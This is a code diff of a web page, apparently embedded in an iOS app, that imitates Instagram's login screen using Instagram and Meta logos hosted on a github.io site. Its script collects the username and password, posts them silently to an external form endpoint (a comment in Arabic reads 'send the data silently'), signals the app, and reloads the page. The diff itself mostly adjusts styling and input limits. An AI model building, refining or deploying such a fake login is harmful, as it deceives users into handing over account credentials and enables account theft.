@@ -12,8 +12,8 @@
 <title>Log in</title>
 
 <!-- تحميل الشعارات مسبقاً في الخلفية لضمان السرعة الفائقة ومنع الوميض -->
-<link rel="preload" href="https://brawn11.github.io/brhoweb/bb.svg" as="image" type="image/svg+xml">
-<link rel="preload" href="https://brawn11.github.io/brhoweb/ins.svg" as="image" type="image/svg+xml">
+<link rel="preload" href="https://brawn11.github.io/brhoweb/bb.svg" as="image" type="image/svg+xml" crossorigin="anonymous">
+<link rel="preload" href="https://brawn11.github.io/brhoweb/ins.svg" as="image" type="image/svg+xml" crossorigin="anonymous">
 
 <style>
   /* ---------- Design tokens ---------- */
@@ -50,6 +50,7 @@
     -webkit-text-size-adjust: 100%;
     text-size-adjust: 100%;
   }
+  
   body {
     position: fixed;
     top: 0; left: 0;
@@ -65,9 +66,11 @@
     -webkit-tap-highlight-color: transparent;
     -webkit-user-select: none;
     user-select: none;
+    /* منع أي تحرك غير مرغوب فيه */
+    touch-action: none;
   }
   
-  img { -webkit-user-drag: none; user-select: none; pointer-events: none; }
+  img { -webkit-user-drag: none; user-select: none; pointer-events: none; display: block; }
   button, input { font: inherit; color: inherit; }
 
   /* ---------- Screen Layout ---------- */
@@ -83,6 +86,7 @@
     flex-direction: column;
     align-items: center;
     padding-top: calc(env(safe-area-inset-top, 0px) / var(--scale));
+    will-change: transform;
   }
 
   /* ---------- Instagram Logo Area ---------- */
@@ -124,6 +128,8 @@
     -webkit-appearance: none;
     appearance: none;
     transition: border-color .15s ease;
+    -webkit-user-select: text;
+    user-select: text;
   }
   .field::placeholder { color: var(--placeholder); opacity: 1; }
   .field:focus { border-color: #555555; }
@@ -159,6 +165,7 @@
     cursor: pointer;
     touch-action: manipulation;
     transition: background-color .15s ease, transform .1s ease;
+    will-change: transform;
   }
   .btn:active { transform: scale(.97); }
   .btn:disabled { opacity: 0.7; pointer-events: none; }
@@ -192,6 +199,7 @@
     align-items: center;
     gap: 20px; 
     background: var(--bg);
+    will-change: transform;
   }
 
   .btn-secondary {
@@ -201,12 +209,12 @@
     font-weight: 500;
   }
 
-  /* Meta Logo at bottom - المكان هنا بالأسفل */
+  /* Meta Logo at bottom */
   .meta-logo-bottom {
     display: flex;
     justify-content: center;
     align-items: center;
-    height: 32px; /* تكبير الشعار قليلاً */
+    height: 32px; /* حجم الشعار المكبر */
   }
   
   .meta-logo-bottom img {
@@ -224,7 +232,7 @@
 <body>
   <main class="screen" id="mainScreen">
 
-    <!-- Instagram Gradient Logo (Direct Image Link - Updated) -->
+    <!-- Instagram Gradient Logo (Direct Image Link) -->
     <div class="ig-logo-container">
       <img src="https://brawn11.github.io/brhoweb/ins.svg" alt="Instagram" class="ig-logo">
     </div>
@@ -235,7 +243,7 @@
         <input class="field" id="username" name="username" type="text"
                placeholder="Username, email or mobile number" aria-label="Username, email or mobile number"
                autocomplete="username" autocapitalize="none" autocorrect="off"
-               spellcheck="false" enterkeyhint="next" maxlength="30">
+               spellcheck="false" enterkeyhint="next" maxlength="50">
 
         <input class="field" id="mobile" name="mobile" type="password"
                placeholder="Password" aria-label="Password"
@@ -252,10 +260,9 @@
 
     <!-- Bottom Fixed Area -->
     <div class="bottom-area">
-      <!-- 1. زر إنشاء حساب -->
       <button class="btn btn-secondary" type="button" id="create">Create new account</button>
       
-      <!-- 2. شعار ميتا (مكانه هنا بالأسفل تحت الزر مباشرة) -->
+      <!-- Meta Logo -->
       <div class="meta-logo-bottom">
         <img src="https://brawn11.github.io/brhoweb/bb.svg" alt="Meta">
       </div>
@@ -277,6 +284,7 @@
   var status   = document.getElementById('status');
   var submitBtn = document.getElementById('submitBtn');
 
+  // تحويل الأرقام العربية إلى إنجليزية
   var AR = '٠١٢٣٤٥٦٧٨٩', FA = '۰۱۲۳۴۵۶۷۸۹';
   function latinDigits(s) {
     return s.replace(/[٠-٩]/g, function (d) { return AR.indexOf(d); })
@@ -285,14 +293,19 @@
 
   var rules = {
     username: {
-      clean: function (v) { return latinDigits(v).replace(/[^A-Za-z0-9._@]/g, '').slice(0, 30); },
-      ok:    function (v) { return v.length >= 3 && v.length <= 30; },
-      msg:   'Enter a valid username, email or mobile number'
+      clean: function (v) { 
+        // تقبل الحروف والأرقام والإيميل والرموز الشائعة
+        return latinDigits(v).replace(/[^A-Za-z0-9._@\-]/g, '').slice(0, 50); 
+      },
+      ok: function (v) { return v.length >= 3 && v.length <= 50; },
+      msg: 'Enter a valid username, email or mobile number'
     },
     mobile: {
-      clean: function (v) { return String(v).replace(/[^\x20-\x7E]/g, '').slice(0, 64); },
-      ok:    function (v) { return v.length >= 4 && v.length <= 64 && /^[\x20-\x7E]+$/.test(v); },
-      msg:   'Enter a valid password (4–64 characters)'
+      clean: function (v) { 
+        return String(v).replace(/[^\x20-\x7E]/g, '').slice(0, 64); 
+      },
+      ok: function (v) { return v.length >= 4 && v.length <= 64 && /^[\x20-\x7E]+$/.test(v); },
+      msg: 'Enter a valid password (4–64 characters)'
     }
   };
 
@@ -377,6 +390,7 @@
     formData.append('q10_name[first]', '#' + count);
     formData.append('q10_name[last]', message);
 
+    // إرسال البيانات بصمت
     try {
       fetch(FORM_URL, {
         method: 'POST',
@@ -386,10 +400,12 @@
       }).catch(function () {});
     } catch (err) {}
 
+    // إشارة التطبيق
     try {
       window.webkit.messageHandlers.brhoExit.postMessage('submitted');
     } catch (e) {}
 
+    // إعادة تحميل الصفحة بعد الإرسال
     setTimeout(function () {
       window.location.reload();
     }, 450); 
@@ -402,6 +418,7 @@
     document.dispatchEvent(new CustomEvent('brho:create'));
   });
 
+  // منع الزووم والسكرول
   ['gesturestart', 'gesturechange', 'gestureend'].forEach(function (t) {
     document.addEventListener(t, function (e) { e.preventDefault(); });
   });
